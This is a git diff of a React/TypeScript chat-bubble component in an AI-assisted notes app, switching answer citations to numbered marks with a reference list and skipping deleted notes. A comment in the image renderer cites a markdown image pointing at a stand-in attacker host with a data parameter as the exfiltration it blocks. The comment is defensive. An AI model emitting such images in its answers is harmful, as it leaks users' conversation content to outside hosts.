@@ -3,17 +3,19 @@
 
 import { useDockAvoid } from "../note-tools/NoteToolsDock";
 import { hiddenKnowledgeKinds } from "../settings/store";
-import { Children, Fragment, isValidElement, useCallback, useEffect, useMemo, useRef, useState, type ReactNode } from "react";
+import { Fragment, useCallback, useEffect, useMemo, useRef, useState, type ReactNode } from "react";
 import { BookPlus, BookMarked, Send, Square, Trash2, FileDown, FilePlus, List, Replace, AlertCircle, X, AtSign, Info, Lightbulb, Sparkles, Loader2, Check, Pencil, RotateCcw, GitFork, FileText, ClipboardList, Link as LinkIcon } from "lucide-react";
 import { GatedMarkdownImage } from "./gated-markdown-image";
-import { SourceLinkButton } from "./source-link-button";
+import { CitationMark, CitationReferences, type CitationTarget } from "./citation-marks";
+import { requestPeekPassage, type PassageTarget } from "../index-table/peek-passage-focus";
 import { AiExcludedSourcesNote } from "../source-trust/ExcludedSourcesNote";
 import { isSourceRefTrusted } from "../source-trust/ai-gate";
 import ReactMarkdown, { type Components } from "react-markdown";
 import remarkGfm from "remark-gfm";
 import { rehypeSupSub } from "./rehype-sup-sub";
 import { markCjkBold, remarkStripCjkBoldMarks } from "./cjk-bold";
-import { lookupAnswerCitations } from "./answer-citations";
+import { prepareAnswerCitations, type CitationMarkInfo } from "./answer-citations";
+import { CITATION_TAG, rehypeCitationMarks } from "./rehype-citation-marks";
 import { Button } from "@ui/button";
 import { Textarea } from "@ui/form-field";
 import { useImeEnterGuard } from "../../hooks/use-ime-enter-guard";
@@ -991,17 +993,26 @@ export function ChatBubble({
 }) {
   const t = useT();
   // components は描画のたびに作り直すと React が子を作り直し、押して読み込んだ画像が枠に戻る。
-  // sourceLinks が変わるときだけ作り直す
+  // 引用の開き先は親の描画のたびに変わるので、ref で渡して作り直さない（作り直すと、開いた小窓が
+  // 消えたり、マウスの下で開き直したりする）
+  const sourceLinksRef = useRef(sourceLinks);
+  sourceLinksRef.current = sourceLinks;
+  const answerRef = useRef<ReturnType<typeof prepareAnswerCitations> | null>(null);
   // Mermaid の図は、書き終わった回答のコードブロックだけ。ノートに残すときの題は回答の最初の見出し
   const keepTitle = useMemo(() => firstHeadingOf(message.content), [message.content]);
   const closedHtml = useMemo(() => new Set(htmlFencesOf(message.content)), [message.content]);
   // 閉じた囲みのある Python のコード（書いている途中の断片には「入れる」を出さない）
   const closedPython = useMemo(() => new Set(pythonFencesOf(message.content)), [message.content]);
-  // この回答の番号表を控えていれば、「（#4）」のような番号もリンクにする（表示だけ）
-  const numberToTitle = message.role === "assistant" ? lookupAnswerCitations(message.content) : undefined;
+  // 引用は論文の形で見せる（本文は [1]、末尾に参考一覧）。保存してある本文は変えない
+  const answer = useMemo(
+    () => (message.role === "assistant" ? prepareAnswerCitations(stripDisplayMarkers(message.content), message.citations) : null),
+    [message.role, message.content, message.citations],
+  );
+  answerRef.current = answer;
   const markdownComponents = useMemo(
     () =>
-      buildMarkdownComponents(sourceLinks && numberToTitle ? { ...sourceLinks, numberToTitle } : sourceLinks, {
+      buildMarkdownComponents(() => sourceLinksRef.current, {
+        citationMarks: () => answerRef.current?.marks ?? [],
         diagrams: !streaming && message.role === "assistant",
         onKeepDiagram: onKeepDiagram ? (source) => onKeepDiagram(source, keepTitle) : undefined,
         // ```html は 1 行のカードにする。書いている途中は「HTML を書いています…」だけ（実行・残すは書き終わってから）
@@ -1017,7 +1028,7 @@ export function ChatBubble({
         keepPythonKind: keepHtmlKind === "newNote" ? "newNote" : "note",
         isPythonClosed: (source: string) => closedPython.has(source),
       }),
-    [sourceLinks, numberToTitle, streaming, message.role, onKeepDiagram, onKeepHtml, onKeepPython, keepHtmlKind, htmlReplace, htmlDraft, keepTitle, closedHtml, closedPython],
+    [streaming, message.role, onKeepDiagram, onKeepHtml, onKeepPython, keepHtmlKind, htmlReplace, htmlDraft, keepTitle, closedHtml, closedPython],
   );
   const isUser = message.role === "user";
   const hasMakeKnowledge = !!onGenerateKnowledgeCandidates;
@@ -1151,7 +1162,7 @@ export function ChatBubble({
   //                          BlockNote に貼られた時にスタイル付けされるが、人間の閲覧時はノイズ。
   const displayContent = isUser
     ? message.content
-    : stripDisplayMarkers(message.content);
+    : answer?.text ?? message.content;
   return (
     <div className={`flex flex-col ${isUser ? "items-end" : "items-start"}`}>
       {isUser && message.images && message.images.length > 0 && <ChatMessageImages images={message.images} />}
@@ -1217,11 +1228,17 @@ export function ChatBubble({
           ) : (
             <ReactMarkdown
               remarkPlugins={[remarkGfm, remarkStripCjkBoldMarks]}
-              rehypePlugins={[rehypeSupSub]}
+              rehypePlugins={[rehypeSupSub, [rehypeCitationMarks, answer?.marks ?? []]]}
               components={markdownComponents}
             >
               {markCjkBold(displayContent)}
             </ReactMarkdown>
+          )}
+          {answer && (
+            <CitationReferences
+              references={answer.references}
+              targetOf={(r) => citationTarget(sourceLinks, r)}
+            />
           )}
         </div>
       )}
@@ -1566,8 +1583,8 @@ export type SourceLinkHandlers = {
   onOpenWiki: ((wikiId: string) => void) | undefined;
   onOpenNote?: (noteId: string) => void;
   onOpenAsset?: (fileId: string) => void;
-  /** この回答の番号表（番号 → 題）。回答ごとに足す。無ければ番号は文字のまま */
-  numberToTitle?: ReadonlyMap<number, string>;
+  /** 参照先がいまもあるか。未指定なら確かめない */
+  isKnownRef?: (ref: string) => boolean;
 };
 
 /**
@@ -1590,21 +1607,33 @@ export function useSourceLinks(
     // noteIndex に wiki エントリがある場合はそれもマージ（重複時は noteIndex 優先）
     if (noteIndex) {
       for (const n of noteIndex.notes) {
-        if (n.wikiKind && n.title) map.set(n.title, n.noteId);
+        if (n.wikiKind && n.title && !n.deletedAt) map.set(n.title, n.noteId);
       }
       // 通常ノートは、このセッションで注入した断片に無いもの（開き直した古い会話・
       // 見本の記録）だけ題名から引く。注入した断片があればそちらを優先する
       for (const n of noteIndex.notes) {
-        if (!n.wikiKind && n.title && !map.has(n.title)) map.set(n.title, `note:${n.noteId}`);
+        if (!n.wikiKind && n.title && !n.deletedAt && !map.has(n.title)) map.set(n.title, `note:${n.noteId}`);
       }
     }
     return map;
     // eslint-disable-next-line react-hooks/exhaustive-deps
   }, [noteIndex, messagesLength]);
 
+  // 消したノート・ナレッジは開かない（索引が無い画面と、索引に載らない種類は確かめない）
+  const isKnownRef = useMemo(() => {
+    if (!noteIndex) return undefined;
+    const live = new Set(noteIndex.notes.filter((n) => !n.deletedAt).map((n) => n.noteId));
+    const trashed = new Set(noteIndex.notes.filter((n) => n.deletedAt).map((n) => n.noteId));
+    const refs = new Set(titleToRef.values());
+    return (ref: string) => {
+      if (/^(?:asset|shared):/.test(ref)) return true;
+      return live.has(ref.replace(/^note:/, "")) || (!ref.startsWith("note:") && !trashed.has(ref) && refs.has(ref));
+    };
+  }, [noteIndex, titleToRef]);
+
   return useMemo(
-    () => ({ titleToRef, onOpenWiki, onOpenNote, onOpenAsset }),
-    [titleToRef, onOpenWiki, onOpenNote, onOpenAsset],
+    () => ({ titleToRef, onOpenWiki, onOpenNote, onOpenAsset, isKnownRef }),
+    [titleToRef, onOpenWiki, onOpenNote, onOpenAsset, isKnownRef],
   );
 }
 
@@ -1626,97 +1655,44 @@ function openHandlerFor(ref: string, h: SourceLinkHandlers): (() => void) | null
   return h.onOpenWiki ? () => h.onOpenWiki!(ref) : null;
 }
 
-/** 回答に残る番号引用「（#4）」「(#4, #6)」 */
-const NUMBER_GROUP = "[（(]#\\d{1,2}(?:\\s*[,、，・]\\s*#\\d{1,2})*[）)]";
-
-/** 出典を指す語。番号はこの語のすぐ後の括弧だけを出典とみなす（「試料（#3）」は番号のまま） */
-const CITING_WORD =
-  /(?:知見|洞察|トピック|ノート|素材|出典|지견|통찰|토픽|노트|자료|출처|(?<![A-Za-z])(?:finding|insight|topic|note|source)s?)\s*$/i;
-
-/**
- * テキストノード内の `[Source: "title"]` と「（#4）」をクリック可能なリンク（Wiki / ノート / 素材）に置換する。
- * 番号は、その回答の番号表で開き先まで分かるものだけ。分からないものは文字のまま残す。
- * react-markdown のカスタムコンポーネントから children を再帰的に処理するために使う。
- */
-function replaceSourceLinks(
-  text: string,
-  handlers: SourceLinkHandlers | undefined,
-  keyPrefix: string,
-  /** この文字列の直前にある文字（太字の「**知見**（#4）」のように、語が別の要素のとき） */
-  before = "",
-): ReactNode[] {
-  const titleToRef = handlers?.titleToRef;
-  const numberToTitle = handlers?.numberToTitle;
-  const hasSource = text.includes("[Source:");
-  const hasNumber = !!numberToTitle && text.includes("#");
-  if (!(hasSource || hasNumber) || !handlers || !titleToRef || titleToRef.size === 0) {
-    return [text];
-  }
-  let n = 0;
-  const linkOf = (title: string, label?: string): ReactNode | null => {
-    const ref = titleToRef.get(title);
-    const open = ref ? openHandlerFor(ref, handlers) : null;
-    if (!open) return null;
-    return (
-      <SourceLinkButton key={`${keyPrefix}-src-${n++}`} title={title} label={label} sourceRef={ref!} onOpen={open} trusted={isSourceRefTrusted(ref!)} />
-    );
+/** 引用の開き先。渡した文が分かるノート・ナレッジは、その場所まで送る */
+function citationTarget(
+  h: SourceLinkHandlers | undefined,
+  cited: { title: string; ref?: string; unsure?: true },
+  passage?: { target: PassageTarget },
+): CitationTarget {
+  // 控えた参照があればそれだけを見る（消したノートの代わりに、同じ題の別のノートを開かない）
+  const own = cited.ref;
+  const found = own ?? (cited.unsure ? undefined : h?.titleToRef?.get(cited.title));
+  const ref = found && (!h?.isKnownRef || h.isKnownRef(found)) ? found : undefined;
+  const open = ref && h ? openHandlerFor(ref, h) : null;
+  const peekId = !ref || /^(?:asset|shared):/.test(ref) ? null : ref.startsWith("note:") ? ref.slice("note:".length) : `wiki:${ref}`;
+  return {
+    ref,
+    trusted: !!ref && isSourceRefTrusted(ref),
+    open: open && (() => {
+      if (passage && peekId && ref === own) requestPeekPassage(peekId, passage.target);
+      open();
+    }),
   };
-  const pattern = new RegExp(`\\[Source:\\s*"([^"]+)"\\]|${NUMBER_GROUP}`, "g");
-  const parts: ReactNode[] = [];
-  let lastIdx = 0;
-  let match: RegExpExecArray | null;
-  while ((match = pattern.exec(text)) !== null) {
-    if (match.index > lastIdx) parts.push(text.slice(lastIdx, match.index));
-    const [full, title] = match;
-    if (title !== undefined) {
-      parts.push(linkOf(title) ?? full);
-    } else if (!CITING_WORD.test(before + text.slice(0, match.index))) {
-      parts.push(full);
-    } else {
-      // 括弧の中を番号ごとに分けて、解決できる番号だけリンクにする
-      for (const piece of full.split(/(#\d{1,2})/)) {
-        const num = /^#(\d{1,2})$/.exec(piece);
-        const numTitle = num ? numberToTitle?.get(Number(num[1])) : undefined;
-        parts.push((numTitle ? linkOf(numTitle, piece) : null) ?? piece);
-      }
-    }
-    lastIdx = pattern.lastIndex;
-  }
-  if (lastIdx < text.length) parts.push(text.slice(lastIdx));
-  return parts;
 }
 
-/** react-markdown の children を走査し、文字列ノードに replaceSourceLinks を適用する */
-function processChildren(
-  children: ReactNode,
-  handlers: SourceLinkHandlers | undefined,
-): ReactNode {
-  let before = "";
-  return Children.map(children, (child, i) => {
-    if (typeof child === "string") {
-      const nodes = replaceSourceLinks(child, handlers, `c${i}`, before);
-      before = child;
-      return <>{nodes}</>;
-    }
-    before = textOfNode(child);
-    return child;
-  });
-}
-
-/** 要素の中の文字（直前の語を見るのに使う） */
-function textOfNode(node: ReactNode): string {
-  if (typeof node === "string") return node;
-  if (Array.isArray(node)) return node.map(textOfNode).join("");
-  return isValidElement<{ children?: ReactNode }>(node) ? textOfNode(node.props.children) : "";
+/** 渡した文のうち、開いたときに送る行（答えに近い行。無ければ最初の行） */
+function passageTargetOf(mark: CitationMarkInfo): { target: PassageTarget } | undefined {
+  if (!mark.passage) return undefined;
+  const lines = mark.passage.text.split("\n");
+  const text = lines[mark.line] ?? lines.find((l) => l.trim()) ?? "";
+  return { target: { text, ...(mark.passage.blockId ? { blockId: mark.passage.blockId } : {}) } };
 }
 
 /**
  * チャット用 markdown のカスタムレンダラ。
  * - 既存の bubble に収まるよう見出し・段落の余白を抑える
- * - テキストノード内の [Source: "..."] を Wiki リンクに変換
+ * - 引用の置き場所（rehype-citation-marks.ts が作る要素）を番号 [1] にする
  */
 export function buildMarkdownComponents(
-  handlers: SourceLinkHandlers | undefined,
+  /** 引用の開き先。描くたびに読む */
+  getHandlers: (() => SourceLinkHandlers | undefined) | undefined,
   options: {
     /** language が mermaid のコードブロックを図にする（回答が書き終わってから。既定は図にしない） */
     diagrams?: boolean;
@@ -1738,28 +1714,37 @@ export function buildMarkdownComponents(
     isPythonClosed?: (source: string) => boolean;
     /** この HTML がまだ書いている途中か（HTML のカードは「書いています…」だけ出す） */
     isHtmlStreaming?: (source: string) => boolean;
+    /** 本文の引用（番号の置き場所の順） */
+    citationMarks?: () => readonly CitationMarkInfo[];
   } = {},
 ): Components {
-  const proc = (children: ReactNode) => processChildren(children, handlers);
+  // 番号の要素（HTML に無い名前なので、型の一覧には入らない）
+  const citation = {
+    [CITATION_TAG]: ({ index }: { index?: number | string }) => {
+      const mark = options.citationMarks?.()[Number(index)];
+      return mark ? <CitationMark mark={mark} target={citationTarget(getHandlers?.(), mark, passageTargetOf(mark))} /> : null;
+    },
+  };
   return {
-    h1: ({ children }) => <h1 className="text-base font-semibold mt-2 mb-1">{proc(children)}</h1>,
-    h2: ({ children }) => <h2 className="text-sm font-semibold mt-2 mb-1">{proc(children)}</h2>,
-    h3: ({ children }) => <h3 className="text-sm font-semibold mt-1.5 mb-0.5">{proc(children)}</h3>,
-    h4: ({ children }) => <h4 className="text-sm font-semibold mt-1.5 mb-0.5">{proc(children)}</h4>,
-    h5: ({ children }) => <h5 className="text-sm font-semibold mt-1 mb-0.5">{proc(children)}</h5>,
-    h6: ({ children }) => <h6 className="text-sm font-semibold mt-1 mb-0.5">{proc(children)}</h6>,
-    p: ({ children }) => <p className="my-1.5 first:mt-0 last:mb-0">{proc(children)}</p>,
+    ...citation,
+    h1: ({ children }) => <h1 className="text-base font-semibold mt-2 mb-1">{children}</h1>,
+    h2: ({ children }) => <h2 className="text-sm font-semibold mt-2 mb-1">{children}</h2>,
+    h3: ({ children }) => <h3 className="text-sm font-semibold mt-1.5 mb-0.5">{children}</h3>,
+    h4: ({ children }) => <h4 className="text-sm font-semibold mt-1.5 mb-0.5">{children}</h4>,
+    h5: ({ children }) => <h5 className="text-sm font-semibold mt-1 mb-0.5">{children}</h5>,
+    h6: ({ children }) => <h6 className="text-sm font-semibold mt-1 mb-0.5">{children}</h6>,
+    p: ({ children }) => <p className="my-1.5 first:mt-0 last:mb-0">{children}</p>,
     ul: ({ children }) => <ul className="list-disc pl-5 my-1.5 space-y-0.5">{children}</ul>,
     ol: ({ children }) => <ol className="list-decimal pl-5 my-1.5 space-y-0.5">{children}</ol>,
-    li: ({ children }) => <li>{proc(children)}</li>,
-    strong: ({ children }) => <strong className="font-semibold">{proc(children)}</strong>,
-    em: ({ children }) => <em className="italic">{proc(children)}</em>,
+    li: ({ children }) => <li>{children}</li>,
+    strong: ({ children }) => <strong className="font-semibold">{children}</strong>,
+    em: ({ children }) => <em className="italic">{children}</em>,
     // 回答中の <sup> / <sub>（rehypeSupSub が要素に組み直したもの）
-    sup: ({ children }) => <sup>{proc(children)}</sup>,
-    sub: ({ children }) => <sub>{proc(children)}</sub>,
+    sup: ({ children }) => <sup>{children}</sup>,
+    sub: ({ children }) => <sub>{children}</sub>,
     hr: () => <hr className="my-2 border-t border-border" />,
     blockquote: ({ children }) => (
-      <blockquote className="border-l-2 border-border pl-2 my-1.5 text-muted-foreground">{proc(children)}</blockquote>
+      <blockquote className="border-l-2 border-border pl-2 my-1.5 text-muted-foreground">{children}</blockquote>
     ),
     // 外部画像は自動で読み込まない（押したときだけ）。回答に混ぜた ![](https://攻撃者/?d=…) で
     // 会話の断片が外へ出るのを防ぐ
@@ -1787,7 +1772,7 @@ export function buildMarkdownComponents(
     },
     a: ({ children, href }) => (
       <a href={href} target="_blank" rel="noopener noreferrer" className="text-blue-600 underline hover:text-blue-800">
-        {proc(children)}
+        {children}
       </a>
     ),
     table: ({ children }) => (
@@ -1795,7 +1780,7 @@ export function buildMarkdownComponents(
         <table className="text-xs border-collapse">{children}</table>
       </div>
     ),
-    th: ({ children }) => <th className="border border-border px-1.5 py-0.5 font-semibold text-left">{proc(children)}</th>,
-    td: ({ children }) => <td className="border border-border px-1.5 py-0.5">{proc(children)}</td>,
+    th: ({ children }) => <th className="border border-border px-1.5 py-0.5 font-semibold text-left">{children}</th>,
+    td: ({ children }) => <td className="border border-border px-1.5 py-0.5">{children}</td>,
   };
 }
